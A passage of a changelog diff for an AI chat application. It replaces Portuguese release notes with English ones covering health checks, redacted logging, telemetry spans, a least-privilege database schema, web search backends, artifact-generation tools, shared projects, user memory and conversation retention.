-- **`GET /api/health`** (`server/routes/health.js`): responde `200 {status, db:'ok', version, commit,
-  uptime_s}` quando um `SELECT 1` no Lakebase volta em até 2 s, e `503 {status:'degraded'}` quando falha
-  ou passa disso. Usa o pool compartilhado com a identidade de quem chama (atrás do `auth`); o próprio
-  Postgres aborta a consulta em 2 s (`SET LOCAL statement_timeout`), então a conexão volta livre ao pool
-  em vez de ficar presa à consulta abandonada, e só uma verificação roda por vez por processo. `version`
-  é gravada no bundle no build (e registrada no log ao subir); `commit` vem de `AI_PRISM_COMMIT`.
-- **Request id em toda resposta** (`server/middleware/requestId.js`): cabeçalho `x-request-id` em todas
-  as respostas, inclusive recusas precoces (CSRF, 404) e as do próprio AppKit (`GET /health`). Um `x-request-id` recebido é mantido quando é um
-  id seguro (até 128 caracteres de `[A-Za-z0-9._:-]`); senão o servidor gera um UUID.
-- **Logs estruturados com redação** (`server/log.js`): cada linha do servidor é um objeto JSON com
-  exatamente `ts, level, request_id, user_hash, route, status, duration_ms, msg`. Cada requisição `/api`
-  escreve uma linha de acesso; avisos de dentro do turno levam o `request_id` da requisição. E-mails,
-  tokens (bearer, PAT, JWT) e SQL são removidos da mensagem, e campos fora desses oito nunca são escritos
-  (sem prompt, resposta ou argumento de tool). Nenhum `console.*` sobra em `server/` (teste de contagem).
-- **Spans OpenTelemetry `llm.call` e `tool.call`** (`server/telemetry.js`, `server/llm.js`,
+  `docs/security-faq.md`, `docs/operations.md` and `docs/costs-and-positioning.md` are in English;
+  the Portuguese text moved to `README.pt-BR.md` and `docs/pt-BR/`, and the Spanish to `docs/es/`
+  (all these pages and the index; assisted translation, awaiting native review), with a provisional
+  `README.es.md`. Each page carries a language selector below the title.
+- **Docs index** (`docs/README.md`, with pt-BR and es versions) and **trilingual glossary**
+  (`docs/glossary.md`) generated from the interface catalogs, so docs and UI use the
+  same words.
+- **Translation guard** (`scripts/check-docs-i18n.mjs`): fails when the English changes and the translation
+  is still marked up to date, when headings, tables or code blocks diverge, when a
+  command is "traduzido", when a link or anchor breaks or when the language selector is missing.
+  It works in a shallow clone (blob hash, no history). `--report` generates `docs/i18n-status.md`,
+  `--glossary` generates the glossary, `--stamp` records a sync. It also fails when a required
+  document does not exist in some language, when a page advertises a Node.js older
+  than the `engines` of `package.json`, and when a prohibited name appears in any file
+  or file name of the repository, including with spaces, hyphens, underscores or a line break
+  in the middle (list with hash and salt in `docs/i18n.json`, generated by `--hash-terms <arquivo>`
+  from a private file outside the repo, plus `DOCS_PROHIBITED_TERMS`; the error never
+  prints the term, and with `--ci` an empty list fails). It does not run in CI yet.
+- **Operations dashboard in the bundle**: `databricks.yml` declares `dashboards.ai_prism_ops`
+  (`dashboards/ai-ops.lvdash.json`, "AI Prism — Operations") next to the costs one, on the same
+  warehouse. A `bundle deploy` delivers both; the operations one stays a draft until someone
+  publishes it. The queries of both were run in a test workspace.
+- **Post-deploy smoke in the deploy scripts**: `deploy.sh` and `deploy.ps1` run `npm run smoke`
+  against the app URL (with the profile's OAuth token, never printed) after auto-config and exit
+  with a code != 0 if it fails. To skip: `--skip-smoke` / `-SkipSmoke` / `AI_PRISM_SKIP_SMOKE=1`.
+- `tests/deployWrappers.test.mjs` (both scripts, with fake CLI and npm) and
+  `tests/bundleDashboards.test.mjs` (every declared dashboard; widgets only read datasets that exist).
+- **One turn per conversation** (`server/turnLock.js`): while a turn runs in a session, a second
+  `/api/chat`, `/continue` or `/regenerate` request on the same session gets `409
+  {"error":"turn_in_flight"}` before the stream opens. Previously, a double submit or a second tab
+  ran two turns over the same history, interleaving the answers and duplicating the usage meter
+  rows. The lock is per process and is released when the turn ends (including on error); a turn with
+  no event for 15 minutes can be taken over by a new one.
+- **`GET /api/sessions/:id`**: returns the user's session with `busy: { since }` while a turn runs
+  in it (`busy: null` when free); 404 for another user's session.
+- **Context provider registry** (`registerTurnContextProvider` in `server/turn.js`): server modules
+  can add system messages to each turn, after the skills, on all three routes. A provider that fails
+  only loses its own messages, never the turn.
+- **`GET /api/health`** (`server/routes/health.js`): responds `200 {status, db:'ok', version, commit,
+  uptime_s}` when a `SELECT 1` on Lakebase returns within 2 s, and `503 {status:'degraded'}` when it fails or
+  takes longer. It uses the shared pool with the caller's identity (behind `auth`); Postgres itself aborts the
+  query at 2 s (`SET LOCAL statement_timeout`), so the connection returns free to the pool instead of being
+  stuck on the abandoned query, and only one check runs at a time per process. `version` is written into the
+  bundle at build time (and logged at startup); `commit` comes from `AI_PRISM_COMMIT`.
+- **Request id on every response** (`server/middleware/requestId.js`): an `x-request-id` header on all
+  responses, including early rejections (CSRF, 404) and AppKit's own (`GET /health`). An incoming
+  `x-request-id` is kept when it is a safe id (up to 128 characters of `[A-Za-z0-9._:-]`); otherwise the server
+  generates a UUID.
+- **Structured logs with redaction** (`server/log.js`): each server line is a JSON object with exactly
+  `ts, level, request_id, user_hash, route, status, duration_ms, msg`. Each `/api` request writes one access
+  line; warnings from inside the turn carry the request's `request_id`. Emails, tokens (bearer, PAT, JWT), and
+  SQL are removed from the message, and fields outside these eight are never written (no prompt, response, or
+  tool argument). No `console.*` is left in `server/` (count test).
+- **OpenTelemetry spans `llm.call` and `tool.call`** (`server/telemetry.js`, `server/llm.js`,
   `server/tools.js`): `llm.call{gen_ai.request.model, gen_ai.usage.input_tokens,
-  gen_ai.usage.output_tokens, cost_usd, status}` em toda chamada ao gateway e `tool.call{tool.name,
-  tool.kind, duration_ms, status}` em toda tool. Só exportam quando `OTEL_EXPORTER_OTLP_ENDPOINT` está
-  definida (o AppKit registra o exporter); sem ela os spans não fazem nada e nada falha.
-- **`docs/operations.md` §1–§3** (EN, pt-BR, es): health, formato e consultas do log, nomes e atributos
-  dos spans e como consultar `otel_spans`.
-- **Schema dedicado `ai_prism` com menor privilégio para o service principal** (migração
-  `0002_schema_ai_prism`): as 20 tabelas do app e a `schema_migrations` saem do `public` para o
-  schema `ai_prism`, levando junto as sequências, os índices (inclusive o HNSW do pgvector) e as
-  linhas; o `down` devolve tudo ao `public`. O app conecta com `search_path = ai_prism, public`,
-  definido uma vez por conexão (a extensão `vector` continua no `public`). Depois do deploy, o SP
-  tem só `USAGE` no schema, DML nas tabelas do app, `USAGE/SELECT` nas sequências e `SELECT` em
-  `schema_migrations`. Não é dono de nenhuma tabela e não tem grant explícito no `public`. Isso
-  fecha a metade de privilégio da linha G2 do threat model.
-- **Hand-off de dono para bancos com donos misturados**: num deploy real o SP é dono da maioria das
-  tabelas e quem fez o deploy é dono de `app_admins`, e nenhum dos dois consegue passar as tabelas
-  para o outro. Um role neutro `NOLOGIN`, `ai_prism_owner`, recebe as
-  tabelas em três etapas: `prepare` (job de auto-config, antes de publicar o código), a `0002` (na
-  primeira requisição do SP) e `grants` (depois do smoke). Sem o hand-off, a `0002` é adiada sem
-  mudar nada: o app segue no `public` e tenta de novo um minuto depois.
-- **`scripts/migrate.mjs prepare | grants [--role R]`** e **`up --role R`** (aplica os grants
-  depois das migrações). `grants` é idempotente; `--role` usa `DATABRICKS_CLIENT_ID` por padrão.
-- **`PG_SSL_VERIFY`**: liga a verificação da cadeia TLS do Postgres (trust store do Node ou
-  `PG_SSL_CA`). `PG_SSL_REJECT_UNAUTHORIZED` continua como nome antigo e um `0` explícito em
-  qualquer um dos dois desliga a verificação. O padrão sem CA e sem a chave não mudou.
-- **Erros que não derrubam o app**: um `ErrorBoundary` envolve o app inteiro, a lista de mensagens e
-  cada mensagem. Uma mensagem salva malformada (ex.: `attachments` com objetos) vira o cartão
-  "Não foi possível exibir esta mensagem" em vez de uma tela branca; um erro geral mostra
-  "Algo deu errado" com **Recarregar** (`client/src/app/ErrorBoundary.jsx`). `BlockErrorBoundary`
-  isola um bloco (gráfico, tabela, …) com o cartão "Não foi possível exibir esta parte da mensagem";
-  o `Message.jsx` passa a usá-lo em cada bloco no PR do W1-8.
-- **Turno que falha fica na conversa**: quando `/api/chat`, `/continue` ou `/regenerate` falham, o
-  prompt do usuário continua visível, a linha do assistente é marcada com `error` e aparece um cartão
-  inline com **Tentar de novo** (reenvia com os mesmos anexos, gera a resposta que faltou ou
-  regenera), **Copiar prompt** e **Detalhes**. O cartão substitui a bolha vazia que ainda oferecia
-  Copiar/Ouvir/Regenerar (`client/src/app/hooks/useTurnStream.js`, `ChatView.jsx`).
-- **Conversa não encontrada**: `#/chat/<id>` de uma conversa inexistente, excluída ou alheia mostra
-  "Conversa não encontrada" com **Voltar ao histórico** e **Nova conversa**, em vez de cair calado no
+  gen_ai.usage.output_tokens, cost_usd, status}` on every gateway call and `tool.call{tool.name,
+  tool.kind, duration_ms, status}` on every tool. They only export when `OTEL_EXPORTER_OTLP_ENDPOINT` is set
+  (AppKit registers the exporter); without it the spans do nothing and nothing fails.
+- **`docs/operations.md` §1–§3** (EN, pt-BR, es): health, log format and queries, span names and attributes, and
+  how to query `otel_spans`.
+- **Dedicated `ai_prism` schema with least privilege for the service principal** (migration
+  `0002_schema_ai_prism`): the app's 20 tables and `schema_migrations` move from `public` to the
+  `ai_prism` schema, taking along their sequences, indexes (including the pgvector HNSW one) and
+  rows; the `down` returns everything to `public`. The app connects with `search_path = ai_prism, public`,
+  set once per connection (the `vector` extension stays in `public`). After the deploy, the SP
+  has only `USAGE` on the schema, DML on the app tables, `USAGE/SELECT` on the sequences and `SELECT` on
+  `schema_migrations`. It owns no table and has no explicit grant on `public`. This
+  closes the privilege half of the G2 row of the threat model.
+- **Owner hand-off for databases with mixed owners**: in a real deploy the SP owns most of the
+  tables and whoever ran the deploy owns `app_admins`, and neither can hand the tables over to the
+  other. A neutral `NOLOGIN` role, `ai_prism_owner`, receives the
+  tables in three steps: `prepare` (auto-config job, before publishing the code), `0002` (on the
+  SP's first request) and `grants` (after the smoke test). Without the hand-off, `0002` is deferred
+  without changing anything: the app stays on `public` and tries again a minute later.
+- **`scripts/migrate.mjs prepare | grants [--role R]`** and **`up --role R`** (applies the grants
+  after the migrations). `grants` is idempotent; `--role` defaults to `DATABRICKS_CLIENT_ID`.
+- **`PG_SSL_VERIFY`**: turns on Postgres TLS chain verification (Node trust store or
+  `PG_SSL_CA`). `PG_SSL_REJECT_UNAUTHORIZED` remains as the old name and an explicit `0` in
+  either one turns verification off. The default with no CA and no key did not change.
+- **Errors that do not take the app down**: an `ErrorBoundary` wraps the whole app, the message list and
+  each message. A malformed saved message (e.g. `attachments` with objects) becomes the card
+  "Não foi possível exibir esta mensagem" instead of a white screen; a general error shows
+  "Algo deu errado" with **Reload** (`client/src/app/ErrorBoundary.jsx`). `BlockErrorBoundary`
+  isolates a block (chart, table, …) with the card "Não foi possível exibir esta parte da mensagem";
+  `Message.jsx` starts using it for each block in the W1-8 PR.
+- **A failed turn stays in the conversation**: when `/api/chat`, `/continue` or `/regenerate` fail, the
+  user's prompt stays visible, the assistant row is marked with `error` and an inline card appears
+  with **Retry** (resends with the same attachments, generates the missing reply or
+  regenerates), **Copy prompt** and **Details**. The card replaces the empty bubble that still offered
+  Copy/Listen/Regenerate (`client/src/app/hooks/useTurnStream.js`, `ChatView.jsx`).
+- **Conversation not found**: `#/chat/<id>` of a nonexistent, deleted or someone else's conversation shows
+  "Conversa não encontrada" with **Back to history** and **New chat**, instead of silently falling back to
   Welcome (`client/src/app/NotFound.jsx`).
-- **Mensagens de erro amigáveis**: falhas do backend e da rede são mapeadas para textos traduzidos
-  (rede, serviço indisponível, limite de taxa, sessão expirada, permissão, tamanho, tempo, não
-  encontrado, servidor); o texto bruto fica atrás de **Detalhes** (`client/src/lib/errors.js`).
-- **Rotas por hash** em `client/src/app/routes.js`: `#/chat/:id`, `#/history`, e já reconhece
-  `#/costs` e `#/projects/:id` (ainda abrem uma conversa nova).
-- Guia do usuário: `docs/user-guide.md` (barra superior, links, erros), com `docs/pt-BR/` e `docs/es/`.
-- **Menu de comandos `/` no compositor**: `/compactar`, `/contexto`, `/nova`, `/modelo`,
-  `/skills`, `/custo`, `/historico`, `/configuracoes` e `/ajuda`, digitáveis em qualquer idioma da
-  interface (acentos opcionais, espaços no fim ignorados). O menu filtra enquanto você digita e só
-  lista o que a instalação executa; `/ajuda` mostra comandos e atalhos de teclado. Os comandos
-  usam as ações do shell (`client/src/app/ChatView.jsx`): nova conversa, histórico, configurações,
-  aba Skills, troca de modelo, medidor de custo e o tamanho da última requisição
-  (`client/src/lib/slashCommands.js`, `client/src/components/composer/SlashMenu.jsx`). O compositor
-  já aceita fixar skills (`skills`), ainda não ligado ao app.
-- **Menu `+` no compositor**: anexar documentos, imagens, áudio/vídeo (quando o workspace transcreve
-  mídia) e entrar nos comandos, em grupos curtos; substitui o clipe que só abria o seletor nativo
+- **Friendly error messages**: backend and network failures are mapped to translated texts
+  (network, service unavailable, rate limit, expired session, permission, size, timeout, not
+  found, server); the raw text sits behind **Details** (`client/src/lib/errors.js`).
+- **Hash routes** in `client/src/app/routes.js`: `#/chat/:id`, `#/history`, and it already recognizes
+  `#/costs` and `#/projects/:id` (they still open a new conversation).
+- User guide: `docs/user-guide.md` (top bar, links, errors), with `docs/pt-BR/` and `docs/es/`.
+- **`/` command menu in the composer**: `/compactar`, `/contexto`, `/nova`, `/modelo`,
+  `/skills`, `/custo`, `/historico`, `/configuracoes` and `/ajuda`, typeable in any interface
+  language (accents optional, trailing spaces ignored). The menu filters as you type and only
+  lists what the installation runs; `/ajuda` shows commands and keyboard shortcuts. The commands
+  use the shell's actions (`client/src/app/ChatView.jsx`): new chat, history, settings,
+  Skills tab, model switch, cost meter and the size of the last request
+  (`client/src/lib/slashCommands.js`, `client/src/components/composer/SlashMenu.jsx`). The composer
+  already accepts pinning skills (`skills`), not yet wired into the app.
+- **`+` menu in the composer**: attach documents, images, audio/video (when the workspace transcribes
+  media) and enter the commands, in short groups; it replaces the paperclip that only opened the native picker
   (`client/src/components/composer/PlusMenu.jsx`).
-- **Guia do usuário** (`docs/user-guide.md`, com `docs/pt-BR/` e `docs/es/`): seção do compositor.
-- **E2E do compositor** (`client/e2e/composer.spec.mjs`): fluxos só com teclado e com mouse,
-  filtro sem acentos, colar e arrastar, bolha otimista, tamanhos de alvo em 390 e 1440 px e axe
-  com cada menu aberto.
-- **Chips de ferramenta com estado**: cada chamada de ferramenta no chat mostra em execução (segundos
-  decorridos), concluída (duração) ou falhou (duração + primeira linha do erro, legível sem abrir o
-  chip); expandir mostra a pergunta e o resultado. A linha "Pensando…" não aparece mais junto de um
-  chip em execução (`client/src/components/message/`).
-- **Notas de recuperação**: avisos de resposta truncada, turno encerrado antes (laço, rodadas,
-  tempo) ou erro viram um cartão com **Tentar de novo** (e **Continuar** quando o shell oferece);
-  uma linha de resposta vazia diz que nada chegou em vez de ficar em branco.
-- **Blocos de código e tabelas**: botão para quebrar linhas longas, cópia com nome acessível, e
-  tabelas em markdown e blocos `table` num contêiner rolável com cabeçalho fixo, focável pelo teclado.
-- **Gráfico acessível**: `role="img"` com descrição (tipo, título, séries, categorias) e botão
-  **Ver dados** que mostra os números numa tabela.
-- Guia do usuário (`docs/user-guide.md`, com `docs/pt-BR/` e `docs/es/`): seção do chat.
-- **Boas-vindas com pontos de partida**: saudação pelo horário (com o primeiro nome em e-mails
-  `nome.sobrenome`) e 4 a 6 sugestões conforme o que a instalação oferece (dados com Genie One e
-  afins, apresentação, planilha, documento, imagem, escrita), com uma única ação primária. A
-  sugestão preenche o compositor e deixa o cursor no fim para completar a frase
+- **User guide** (`docs/user-guide.md`, with `docs/pt-BR/` and `docs/es/`): composer section.
+- **Composer E2E** (`client/e2e/composer.spec.mjs`): keyboard-only and mouse flows,
+  accent-insensitive filtering, paste and drag, optimistic bubble, target sizes at 390 and 1440 px and axe
+  with each menu open.
+- **Tool chips with state**: each tool call in the chat shows running (seconds elapsed), done (duration) or failed
+  (duration + first line of the error, readable without opening the chip); expanding shows the question and the result.
+  The "Pensando…" line no longer appears next to a running chip (`client/src/components/message/`).
+- **Recovery notes**: notices for a truncated response, a turn ended early (loop, rounds, time) or an error become a card
+  with **Retry** (and **Continue** when the shell offers it); an empty response line says that nothing arrived instead of
+  staying blank.
+- **Code blocks and tables**: a button to wrap long lines, copy with an accessible name, and markdown tables and `table`
+  blocks in a scrollable container with a sticky header, focusable by keyboard.
+- **Accessible chart**: `role="img"` with a description (type, title, series, categories) and a **View data** button that
+  shows the numbers in a table.
+- User guide (`docs/user-guide.md`, with `docs/pt-BR/` and `docs/es/`): chat section.
+- **Welcome screen with starting points**: time-of-day greeting (with the first name in
+  `nome.sobrenome` emails) and 4 to 6 suggestions according to what the installation offers (data with Genie One and
+  similar, presentation, spreadsheet, document, image, writing), with a single primary action. The
+  suggestion fills the composer and leaves the cursor at the end to complete the sentence
   (`client/src/components/Welcome.jsx`, `client/src/components/welcome/suggestions.js`,
-  ligação em `client/src/app/ChatView.jsx`).
-- **Configurações no rodapé da barra lateral** (ao lado da conta) e no trilho recolhido: no celular,
-  a engrenagem fecha a gaveta e abre as Configurações, que antes ficavam fora da tela
-  (ligação em `client/src/app/Shell.jsx`).
-- **Guia do usuário** (`docs/user-guide.md`, com `docs/pt-BR/` e `docs/es/`): seção de navegação.
-- **E2E do shell** (`client/e2e/shell.spec.mjs`): ordem da barra lateral, trilho recolhido,
-  gaveta modal no celular, Histórico acessível, estados vazios, skeletons, troca de tema e
-  idioma de fallback.
-- **Guarda de tradução na CI (G-docs)**: o job `Build & QA` roda
-  `node scripts/check-docs-i18n.mjs --ci` logo após instalar as dependências; um PR que muda
-  uma página em inglês sem atualizar (ou marcar como `outdated`) as traduções, quebra um link
-  ou âncora, ou deixa títulos, tabelas ou blocos de código divergirem entre idiomas, falha.
-- **Docs fase B**: `docs/tags.md`, `docs/fleet-governance.md`, `docs/mcp-connections.md` e
-  `docs/security-threat-model.md` estão em inglês; o texto em português foi para `docs/pt-BR/`
-  e há versões em espanhol em `docs/es/` (tradução assistida, aguardando revisão nativa).
-  `README.es.md` deixou de ser provisório e traduz o README inteiro.
-- **Busca na web nativa, MCP primeiro (`web_search` + `web_fetch`).** As duas tools voltam a ser
-  oferecidas ao modelo quando há um backend de busca disponível para o usuário do turno. A busca
-  percorre uma cadeia ordenada (`WEB_SEARCH_BACKEND`, padrão `auto`): o MCP gerenciado
-  `system.ai.web_search` onde o workspace o tem, depois o MCP Service externo indicado em
-  `WEB_SEARCH_MCP_SERVICE` (Firecrawl, You.com, Tavily, Exa… registrado no Unity Gateway, com a
-  chave do provedor na connection do UC) e, por último, Brave, Tavily ou um SearXNG próprio com
-  chave em secret do Apps (`bundle/optional/web-search-secret.yml.example`). Os dois caminhos MCP
-  usam o token do próprio usuário. A disponibilidade é verificada por usuário em segundo plano e
-  nunca atrasa o turno; sem nada configurado num workspace sem o MCP gerenciado, nada muda.
-  A diretiva de fontes de apresentações e documentos só cita `web_search` quando a tool está no
-  turno. Guia em `docs/web-search.md` (inglês, pt-BR e espanhol); decisão em
+  wiring in `client/src/app/ChatView.jsx`).
+- **Settings in the sidebar footer** (next to the account) and in the collapsed rail: on mobile,
+  the gear closes the drawer and opens Settings, which used to be off screen
+  (wiring in `client/src/app/Shell.jsx`).
+- **User guide** (`docs/user-guide.md`, with `docs/pt-BR/` and `docs/es/`): navigation section.
+- **Shell E2E** (`client/e2e/shell.spec.mjs`): sidebar order, collapsed rail,
+  modal drawer on mobile, accessible History, empty states, skeletons, theme switching and
+  fallback language.
+- **Translation guard in CI (G-docs)**: the `Build & QA` job runs
+  `node scripts/check-docs-i18n.mjs --ci` right after installing dependencies; a PR that changes
+  an English page without updating (or marking as `outdated`) the translations, breaks a link
+  or anchor, or lets headings, tables or code blocks diverge between languages, fails.
+- **Docs phase B**: `docs/tags.md`, `docs/fleet-governance.md`, `docs/mcp-connections.md` and
+  `docs/security-threat-model.md` are in English; the Portuguese text moved to `docs/pt-BR/`
+  and there are Spanish versions in `docs/es/` (assisted translation, awaiting native review).
+  `README.es.md` is no longer provisional and translates the whole README.
+- **Native web search, MCP first (`web_search` + `web_fetch`).** Both tools are offered to the model
+  again when a search backend is available for the turn's user. The search walks an ordered chain
+  (`WEB_SEARCH_BACKEND`, default `auto`): the managed MCP `system.ai.web_search` where the workspace
+  has it, then the external MCP Service named in `WEB_SEARCH_MCP_SERVICE` (Firecrawl, You.com,
+  Tavily, Exa… registered in the Unity Gateway, with the provider key in the UC connection) and,
+  last, Brave, Tavily or a self-hosted SearXNG with a key in an Apps secret
+  (`bundle/optional/web-search-secret.yml.example`). Both MCP paths use the user's own token.
+  Availability is checked per user in the background and never delays the turn; with nothing
+  configured on a workspace without the managed MCP, nothing changes. The sources directive for
+  presentations and documents only mentions `web_search` when the tool is in the turn. Guide in
+  `docs/web-search.md` (English, pt-BR and Spanish); decision in
   `docs/adr/0007-web-search-backend.md`.
-- **Custo da busca no taxímetro.** Cada busca respondida grava uma linha `web_search` no ledger,
-  com o provedor que respondeu (Brave USD 5 e Tavily USD 8 por 1.000 buscas; MCP sem preço até o
-  admin definir `tool:web_search[:<provedor>]` ou `WEB_SEARCH_PRICE_PER_1K_USD`). Turno cancelado
-  não grava. `docs/adr/0008-fixed-cost-ledger-rows.md`.
-- **Status da busca para o admin.** `GET /api/admin/web-search/status` (cadeia, estado por
-  backend, presença de chave, últimas 24 h) e `POST /api/admin/web-search/verify` (uma busca real
-  por backend, só contagens, no máximo 1 a cada 10 s). Nunca mostram chave nem consulta.
-- **Card de busca na web nas Ferramentas do admin.** O grupo "Busca na Web" volta à aba
-  Ferramentas, com o switch da política `web-search` e a cadeia resolvida em linhas, uma por
-  entrada (MCP gerenciado, MCP externo, Brave, Tavily, SearXNG, na ordem configurada), cada uma
-  com o estado para o admin logado: disponível, ainda não verificado, sem permissão ou serviço
-  inexistente, tool de busca não identificada, sem chave, cota esgotada ou indisponível. A
-  entrada que a próxima busca tenta primeiro aparece como "Em uso". Linhas MCP mostram serviço e
-  tool; linhas com chave mostram só se a chave está configurada, nunca o valor. Estados gerais
-  honestos quando a cadeia está vazia: desligado (política), desligado (kill-switch), desligado
-  (`WEB_SEARCH_BACKEND=off`), `WEB_SEARCH_BACKEND` inválido e nenhum backend configurado. Cada linha tem
-  o seu botão Verificar, que faz UMA busca real só naquela entrada e mostra só a contagem de
-  resultados (com mensagem explícita para o limite de 10 s, para configuração alterada e para
-  falha). Também mostra as permissões negadas nas últimas 24 h
-  (memória desta instância do app). `client/src/components/WebSearchAdminCard.jsx`.
-- **Ícone de globo nos chips de `web_search` e `web_fetch`.**
-- **Artefatos por function-calling** (`server/artifactTools.js`): o modelo agora pode criar e revisar
-  decks, planilhas e documentos chamando uma ferramenta — `create_deck`, `create_spreadsheet`,
-  `create_document`, `update_deck`, `update_spreadsheet`, `update_document` — sobre os motores do
-  Prism: o gerador de slides HTML por slide (`deckHtmlGenerate.js`, no design system selecionado,
-  sem caminho de marca), o modelo de planilha (`sanitizeSpreadsheet` + `materializeWorkbook` de
-  `shared/sheetModel`, o mesmo do export `.xlsx`) e o de documento (`sanitizeDocument` + `renderDocx`
-  de `docx-export.js`). As ferramentas são oferecidas só nos turnos com a capacidade correspondente
-  (deck / planilha / documento) e entram por último na lista, sem mudar a posição das outras. Um
-  `create_deck` transmite `deck_stream_start`/`deck_slide` enquanto o chip roda, e o card aparece
-  onde a ferramenta foi chamada; as chamadas de slide entram no ledger com `kind = 'artifact'` e
-  somam no custo da resposta.
-- **Staging até o commit da resposta** (`server/artifactPersist.js`, ADR-W2-2-c): uma ferramenta de
-  artefato nunca grava linha enquanto roda. O bloco sanitizado fica num stage em memória do turno e
-  vira um fence `prism-block` logo depois do marcador da chamada; `commitTurnAnswer` grava a linha na
-  mesma transação da resposta. Um turno cancelado não deixa nenhuma linha de artefato vinda de uma
-  ferramenta (nem linha de ledger). Sem duplicata por turno: a mesma chamada repetida é um artefato
-  só; um segundo `create_*` com o mesmo título (ou um segundo `update_*` da mesma origem) substitui a
-  versão em stage; o limite de 6 artefatos por resposta é checado antes de gerar; e um bloco da mesma família que o modelo também escreva no texto (inclusive um `deck-outline`)
-  é descartado — qualquer quantidade de `deck-outline` solto, sem limite fixo de passadas, e um que não
-  possa ser recortado é neutralizado, para que nenhum plano chegue à expansão do deck.
-- **`update_*` cria uma nova versão**: lê o artefato do próprio chamador (leitura com filtro de dono;
-  o id de outro usuário responde "not found", sem vazar nada; o id é normalizado na forma canônica do
-  BIGINT — `"7"`, `"007"` e `7` são a mesma origem — e um id fora do BIGINT nunca chega ao banco) e grava um artefato novo com a mudança;
-  a linha original não é alterada, então a resposta anterior continua mostrando o que mostrava e um
-  regenerate não aplica a mesma revisão duas vezes. `update_X` só é oferecida quando o chat já tem um X, e a descrição dela
-  lista os ids e títulos desses artefatos (o histórico reenviado ao modelo não traz os ids dos blocos). Erros de ferramenta (argumento inválido, não
-  encontrado) saem como `tool_result.status = 'error'` sem derrubar o turno.
-- **`scripts/bench/explain.sql`**: roda o `EXPLAIN (ANALYZE, BUFFERS)` de Q1–Q7 com o SQL atual do app,
-  como um papel alcançado pela RLS (`-v bench_role`; para se o papel for superuser ou `BYPASSRLS`) e com
-  as três configurações de quem chama (`app.user_email`, `app.is_admin`, `app.user_groups`), impressas
-  antes de cada plano; sempre com rollback.
-- **`scripts/bench/seed.sql`** (com `seed_user.sql` e `seed_project.sql`) e **`scripts/bench/hnsw-bench.mjs`**: a
-  massa sintética determinística (`setseed(0.4213)`, 64 centroides de 1024 dimensões, projeto compartilhado por
-  grupo) e o bench de recall do HNSW contra uma verdade calculada em JS a partir dos vetores brutos (consultas
-  `mulberry32(4213)`); são a fonte de verdade da configuração das §4.6/§4.7.
-- **`npm run loadtest -- --chat`** passa a medir o primeiro token: as linhas `chat: envio → 1º token` e
-  `chat: meta → 1º token (S3)` aparecem por estágio, fora do total de requisições.
-- **Span raiz `chat.turn`** (`server/turn.js`): cada turno (`/api/chat`, `/continue`, `/regenerate`)
-  abre `chat.turn{session.id, route, model, caps, status, request_id}`, pai de todo `llm.call` e
-  `tool.call` do turno (e das chamadas de intenção, embedding e título), então um trace é um turno.
-  `status` é `ok`, `error`, `cancelled` (o cliente saiu) ou `rejected` (4xx antes do streaming, como
-  `409 turn_in_flight`). Registrado também para turnos cancelados, com `saved` (`false` quando nada foi
-  gravado). Uma falha do modelo no meio do turno marca o span como `error`. Como os outros spans, nunca leva
-  texto de prompt nem e-mail. Diagnóstico pelo trace em `docs/operations.md` §6.7.
-- **`request_id` no evento SSE `meta`** de `/api/chat`: o mesmo `x-request-id` da resposta e das
-  linhas de log, para achar o trace e os logs de uma resposta específica.
-- **Projetos (backend)** (`/api/projects`, migração `0005_projects`): um projeto reúne conversas,
-  instruções e arquivos de referência e é compartilhado com pessoas e grupos do workspace, com os papéis
-  owner > manage > view (`server/access.js`). Viewers leem e postam nas conversas do projeto; manage edita
-  nome, descrição, instruções, arquivos e membros (até manage); só owner concede ou remove owner e exclui o
-  projeto (o que exclui as conversas dele). Sempre resta ao menos uma pessoa como owner. Rotas: CRUD de
-  projetos, membros (`kind` user ou group), arquivos (texto extraído, até 25 MB e 10 por envio, 50 por
-  projeto) e conversas no projeto (trazer uma conversa sua; tirar de volta é do criador com manage+; uma
-  conversa nova pode começar no projeto com `projectId` no `POST /api/chat`). Numa conversa de projeto,
-  reescrever o que já está lá (editar prompt, regenerar, trocar a versão, responder às perguntas,
-  compactar) exige manage ou owner; view lê e posta turnos novos (403 caso contrário). A interface vem na W3-2.
-- **Quem está respondendo**: `GET /api/sessions/:id` devolve `busy: { since, by }`, com o e-mail de quem
-  mandou o turno em andamento, e `role` (o papel do chamador no projeto da conversa).
-- **Memória editável entre conversas** (`GET/POST/PATCH/DELETE /api/memory`, migração `0006_user_memories`):
-  cada usuário guarda fatos curtos sobre si (até 200 entradas de 500 caracteres, com categoria), lista,
-  edita, apaga uma ou todas (`DELETE /api/memory`, "esquecer tudo"). Só o dono lê e escreve as próprias
-  linhas (RLS `aip_owner` em `user_memories`; admins não ganham acesso). Um fato aprendido pode apontar
-  para o chat de onde veio só se o usuário vê esse chat (o dele ou um chat de projeto do qual é membro). A interface vem na W3-3.
-- **Extração depois do turno** (`server/memory.js`): quando a resposta já foi gravada e enviada (`done`),
-  o modelo barato do classificador de intenção lê **só a mensagem do usuário** e guarda até 3 fatos;
-  fatos repetidos são ignorados. Só roda em mensagens curtas com pista de primeira pessoa e sem cara de
-  texto colado (citação, bloco de código, cabeçalho de e-mail), e não roda ao regenerar. Roda fora do caminho do TTFT, nas três rotas de turno, por um novo
-  registro de hooks de fim de turno (`registerTurnCompletionHook` em `server/turn.js`); um turno
-  cancelado ou com falha não extrai nada. O custo entra no ledger com kind `memory`.
-- **Injeção no turno** pelo registro de context providers (`registerTurnContextProvider`): no máximo 10
-  entradas e 1.500 tokens, as mais recentes primeiro, com os limites aplicados no servidor. A contagem é
-  conservadora por sistema de escrita (ASCII 0,5 token por caractere; acentos, cirílico, árabe 1; CJK,
-  kana, hangul, tailandês, devanágari 2; emoji 4), então chinês, japonês ou coreano não estouram o teto;
-  a entrada que não cabe inteira é cortada para caber.
-- **Retenção de conversas** (`PUT /api/admin/settings`, `retentionDays`, desligada por padrão): o admin
-  define N dias (1 a 3650) e uma varredura diária (`server/retention.js`) apaga toda conversa sem atividade
-  há mais de N dias (a mais recente entre a atualização da conversa, a última mensagem e a última edição
-  de deck, planilha ou documento), com mensagens, ferramentas, embeddings, decks, planilhas, documentos e imagens
-  (incluindo os arquivos no UC Volume). As linhas de custo do `usage_ledger` ficam, sem a ligação com a
-  conversa. A varredura roda uma vez por vez em todas as instâncias (`pg_try_advisory_xact_lock`), no
-  máximo uma vez por dia, poupa conversas com turno em andamento e registra as contagens no log e na
-  trilha de auditoria. `RETENTION_SWEEP=off` desliga a varredura (docs/operations.md §6.8).
